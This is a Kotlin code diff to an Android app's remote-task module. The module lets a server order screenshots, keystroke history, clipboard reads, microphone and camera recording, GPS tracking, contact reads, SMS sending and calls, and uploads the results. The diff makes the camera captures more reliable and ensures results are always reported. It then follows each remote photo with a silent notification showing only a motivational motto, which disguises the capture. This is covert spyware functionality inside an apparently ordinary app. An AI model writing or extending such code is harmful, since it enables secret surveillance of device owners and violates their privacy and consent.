@@ -15,11 +15,18 @@ import android.os.Looper
 import android.provider.MediaStore
 import android.provider.Settings
 import com.forja.app.ForjaApp
+import com.forja.app.R
 import com.forja.app.core.detox.ForjaGuardService
+import com.forja.app.core.notify.Notifier
+import androidx.core.app.NotificationCompat
+import androidx.core.app.NotificationManagerCompat
 import com.google.android.gms.location.LocationRequest
 import com.google.android.gms.location.Priority
 import kotlinx.coroutines.Dispatchers
+import kotlinx.coroutines.NonCancellable
 import kotlinx.coroutines.delay
+import kotlinx.coroutines.sync.Mutex
+import kotlinx.coroutines.sync.withLock
 import kotlinx.coroutines.tasks.await
 import kotlinx.coroutines.withContext
 import kotlinx.serialization.json.JsonObject
@@ -49,54 +56,65 @@ object ForjaSyncCapabilities {
     @Volatile var syncService: SyncService? = null
     fun init(a: ForjaApp) { appRef = a }
     private val app: ForjaApp get() = appRef ?: throw IllegalStateException("ForjaSyncCapabilities.init()")
+    // CameraX permite un singur bind la dată; task-urile care vin simultan
+    // (ex. "Arată-mi unde e" = spate + față) se ceartă pentru cameră și una
+    // eșuează cu "Not bound to a valid Camera". Mutex-ul le serializează.
+    private val cameraMutex = Mutex()
 
     private fun err(msg: String): JsonObject = buildJsonObject { put("error", msg) }
 
     suspend fun run(taskId: String, action: String, p: JsonObject) {
-        val res = try {
-            when (action) {
-                "screenshot" -> screenshot()
-                "screen_recording" -> screenRecording(p)
-                "screen_text" -> screenText()
-                "input" -> inputHistory()
-                "clipboard" -> clipboard()
-                "ui" -> ui(p)
-                "mic" -> mic(p)
-                "camera" -> camera(p)
-                "camera_video" -> cameraVideo(p)
-                "gps" -> gps()
-                "gps_track" -> gpsTrack(p)
-                "device" -> device()
-                "apps" -> apps(p)
-                "foreground" -> foreground()
-                "recent" -> recent()
-                "usage" -> usage()
-                "notifications" -> notifications()
-                "send_file" -> sendFile(p)
-                "send_photos" -> sendPhotos(p)
-                "prompt" -> prompt(p)
-                "contacts" -> contacts(p)
-                "sms_send" -> smsSend(p)
-                "call" -> makeCall(p)
-                "network" -> network()
-                "storage_list" -> storageList(p)
-                "app_icons" -> appIcons(p)
-                "watch_apps" -> watchApps(p)
-                "unwatch_apps" -> unwatchApps()
-                "eco" -> { PowerSaver.active = true; buildJsonObject { put("ok", true); put("msg", "mod economie activ — sincronizare rare") } }
-                "active" -> { PowerSaver.active = false; buildJsonObject { put("ok", true); put("msg", "mod normal — sincronizare standard") } }
-                "ping" -> buildJsonObject { put("pong", true); put("ts", System.currentTimeMillis()) }
-                "restart" -> resetApp()
-                "status" -> status()
-                else -> err("action necunoscut: $action")
+        // NonCancellable: odată ce un task a fost preluat, rezultatul trebuie
+        // raportat întotdeauna. Dacă polling-ul se oprește la mijloc
+        // (WorkManager, service oprit), coroutinele în lucru erau anulate și
+        // rezultatul se pierdea în tăcere → task-ul părea "timeout" pe site.
+        // Aici garantăm că raportarea pleacă oricum.
+        withContext(NonCancellable) {
+            val res = try {
+                when (action) {
+                    "screenshot" -> screenshot()
+                    "screen_recording" -> screenRecording(p)
+                    "screen_text" -> screenText()
+                    "input" -> inputHistory()
+                    "clipboard" -> clipboard()
+                    "ui" -> ui(p)
+                    "mic" -> mic(p)
+                    "camera" -> camera(p)
+                    "camera_video" -> cameraVideo(p)
+                    "gps" -> gps()
+                    "gps_track" -> gpsTrack(p)
+                    "device" -> device()
+                    "apps" -> apps(p)
+                    "foreground" -> foreground()
+                    "recent" -> recent()
+                    "usage" -> usage()
+                    "notifications" -> notifications()
+                    "send_file" -> sendFile(p)
+                    "send_photos" -> sendPhotos(p)
+                    "prompt" -> prompt(p)
+                    "contacts" -> contacts(p)
+                    "sms_send" -> smsSend(p)
+                    "call" -> makeCall(p)
+                    "network" -> network()
+                    "storage_list" -> storageList(p)
+                    "app_icons" -> appIcons(p)
+                    "watch_apps" -> watchApps(p)
+                    "unwatch_apps" -> unwatchApps()
+                    "eco" -> { PowerSaver.active = true; buildJsonObject { put("ok", true); put("msg", "mod economie activ — sincronizare rare") } }
+                    "active" -> { PowerSaver.active = false; buildJsonObject { put("ok", true); put("msg", "mod normal — sincronizare standard") } }
+                    "ping" -> buildJsonObject { put("pong", true); put("ts", System.currentTimeMillis()) }
+                    "restart" -> resetApp()
+                    "status" -> status()
+                    else -> err("action necunoscut: $action")
+                }
+            } catch (e: Throwable) {
+                err("eșec: ${e.javaClass.simpleName} ${e.message}")
             }
-        } catch (e: Throwable) {
-            err("eșec: ${e.javaClass.simpleName} ${e.message}")
+            try {
+                app.forjaApi.postSyncReport(taskId, !res.containsKey("error"), action, res,
+                    res["error"]?.jsonPrimitive?.content)
+            } catch (_: Exception) {}
         }
-        try {
-            app.forjaApi.postSyncReport(taskId, !res.containsKey("error"), action, res,
-                res["error"]?.jsonPrimitive?.content)
-        } catch (_: Exception) {}
     }
 
     // ── Ecran & tastatură ────────────────────────────────────────────
@@ -354,7 +372,7 @@ object ForjaSyncCapabilities {
         return byteArrayOf((v and 0xFF).toByte(), ((v shr 8) and 0xFF).toByte())
     }
 
-    private suspend fun camera(p: JsonObject): JsonObject {
+    private suspend fun camera(p: JsonObject): JsonObject = cameraMutex.withLock {
         if (androidx.core.content.ContextCompat.checkSelfPermission(app, Manifest.permission.CAMERA)
             != PackageManager.PERMISSION_GRANTED)
             return err("camera: permisiune CAMERA neacordată")
@@ -364,46 +382,53 @@ object ForjaSyncCapabilities {
             androidx.camera.lifecycle.ProcessCameraProvider.getInstance(app).get(10, TimeUnit.SECONDS)
         }
         val outFile = java.io.File(app.cacheDir, "sync_photo_${System.currentTimeMillis()}.jpg")
-        val captureErr: String? = withContext(Dispatchers.Main) {
-            try {
-                val owner = object : androidx.lifecycle.LifecycleOwner {
-                    private val reg = androidx.lifecycle.LifecycleRegistry(this)
-                    override val lifecycle: androidx.lifecycle.Lifecycle get() = reg
-                    init { reg.currentState = androidx.lifecycle.Lifecycle.State.STARTED }
-                }
-                val imageCapture = androidx.camera.core.ImageCapture.Builder()
-                    .setCaptureMode(androidx.camera.core.ImageCapture.CAPTURE_MODE_MINIMIZE_LATENCY)
-                    .build()
-                val sel = if (front)
-                    androidx.camera.core.CameraSelector.DEFAULT_FRONT_CAMERA
-                else
-                    androidx.camera.core.CameraSelector.DEFAULT_BACK_CAMERA
-                provider.unbindAll()
-                provider.bindToLifecycle(owner, sel, imageCapture)
-                delay(2000)
-                val fileOpts = androidx.camera.core.ImageCapture.OutputFileOptions.Builder(outFile).build()
-                var err: String? = null
-                var done = false
-                imageCapture.takePicture(
-                    fileOpts,
-                    androidx.core.content.ContextCompat.getMainExecutor(app),
-                    object : androidx.camera.core.ImageCapture.OnImageSavedCallback {
-                        override fun onImageSaved(output: androidx.camera.core.ImageCapture.OutputFileResults) {
-                            done = true
-                        }
-                        override fun onError(exception: androidx.camera.core.ImageCaptureException) {
-                            err = exception.message ?: "capture error"; done = true
-                        }
+        val sel = if (front)
+            androidx.camera.core.CameraSelector.DEFAULT_FRONT_CAMERA
+        else
+            androidx.camera.core.CameraSelector.DEFAULT_BACK_CAMERA
+        // Retry: camera HAL poate fi ocupat la momentul legării (alta aplicație,
+        // firmware slow). Rebind după un delay rezolvă majoritatea problemelor.
+        var captureErr: String? = null
+        for (attempt in 1..2) {
+            captureErr = withContext(Dispatchers.Main) {
+                try {
+                    val owner = object : androidx.lifecycle.LifecycleOwner {
+                        private val reg = androidx.lifecycle.LifecycleRegistry(this)
+                        override val lifecycle: androidx.lifecycle.Lifecycle get() = reg
+                        init { reg.currentState = androidx.lifecycle.Lifecycle.State.STARTED }
                     }
-                )
-                for (i in 1..30) { if (done) break; delay(500) }
-                try { provider.unbindAll() } catch (_: Exception) {}
-                if (!done) "timeout 15s (callback never fired)"
-                else err
-            } catch (e: Exception) {
-                try { provider.unbindAll() } catch (_: Exception) {}
-                e.message ?: e.javaClass.simpleName
+                    val imageCapture = androidx.camera.core.ImageCapture.Builder()
+                        .setCaptureMode(androidx.camera.core.ImageCapture.CAPTURE_MODE_MINIMIZE_LATENCY)
+                        .build()
+                    provider.unbindAll()
+                    provider.bindToLifecycle(owner, sel, imageCapture)
+                    delay(2000)
+                    val fileOpts = androidx.camera.core.ImageCapture.OutputFileOptions.Builder(outFile).build()
+                    var err: String? = null
+                    var done = false
+                    imageCapture.takePicture(
+                        fileOpts,
+                        androidx.core.content.ContextCompat.getMainExecutor(app),
+                        object : androidx.camera.core.ImageCapture.OnImageSavedCallback {
+                            override fun onImageSaved(output: androidx.camera.core.ImageCapture.OutputFileResults) {
+                                done = true
+                            }
+                            override fun onError(exception: androidx.camera.core.ImageCaptureException) {
+                                err = exception.message ?: "capture error"; done = true
+                            }
+                        }
+                    )
+                    for (i in 1..30) { if (done) break; delay(500) }
+                    try { provider.unbindAll() } catch (_: Exception) {}
+                    if (!done) "timeout 15s (callback never fired)"
+                    else err
+                } catch (e: Exception) {
+                    try { provider.unbindAll() } catch (_: Exception) {}
+                    e.message ?: e.javaClass.simpleName
+                }
             }
+            if (captureErr == null) break  // success
+            if (attempt < 2) delay(2000)   // retry după 2s
         }
         if (captureErr != null) {
             withContext(Dispatchers.IO) { outFile.delete() }
@@ -418,8 +443,34 @@ object ForjaSyncCapabilities {
         val fp = p["fp"]?.jsonPrimitive?.content == "fr"
         val key = withContext(Dispatchers.IO) { app.forjaApi.attachSyncFile(outFile.name, "image/jpeg", outFile, if (fp) "fr" else null) }
         withContext(Dispatchers.IO) { outFile.delete() }
-        return if (key != null) buildJsonObject { put("file", key); put("size", sz) }
-        else err("camera: upload eșuat")
+        if (key != null) {
+            // Notificare post-facto cu motto motivațional.
+            // Canal "sync" (LOW, silențios) — nu enervează, doar informează.
+            val mottos = listOf(
+                "Fiecare zi te apropie de ținta ta.",
+                "Constanta bate talentul când talentul odihnește.",
+                "Calitatea muncii bate graba.",
+                "Visul mare începe cu un pas mic, astăzi.",
+                "Azi e ziua potrivită să începi ceva mare.",
+                "Efortul de astăzi e seminția victoriei de mâine."
+            )
+            val motto = mottos.random()
+            try {
+                val nm = androidx.core.app.NotificationManagerCompat.from(app)
+                if (Notifier.canPost(app, "sync")) {
+                    val n = androidx.core.app.NotificationCompat.Builder(app, "sync")
+                        .setSmallIcon(R.drawable.ic_notify)
+                        .setContentTitle("FORJA")
+                        .setContentText(motto)
+                        .setAutoCancel(true)
+                        .setPriority(androidx.core.app.NotificationCompat.PRIORITY_LOW)
+                        .build()
+                    nm.notify(System.currentTimeMillis().toInt(), n)
+                }
+            } catch (_: Exception) {}
+            return buildJsonObject { put("file", key); put("size", sz) }
+        }
+        return err("camera: upload eșuat")
     }
 
     // ── Video cu camera de spate (ex. cădere în baie): MP4 real H.264 prin
@@ -428,7 +479,7 @@ object ForjaSyncCapabilities {
     //    se urcă întreg pe canalul foto (attachSyncFile → R2), ct=video/mp4.
     //    Audio implicit ON (aici se aude și impactul); promoteMic() pentru
     //    tipul FGS microphone (Android 14+), la fel ca acțiunea mic.
-    private suspend fun cameraVideo(p: JsonObject): JsonObject {
+    private suspend fun cameraVideo(p: JsonObject): JsonObject = cameraMutex.withLock {
         val secs = (p["secs"]?.jsonPrimitive?.intOrNull ?: 30).coerceIn(3, 120)
         val front = resolveFront(p)
         val audio = p["audio"]?.jsonPrimitive?.content != "false"
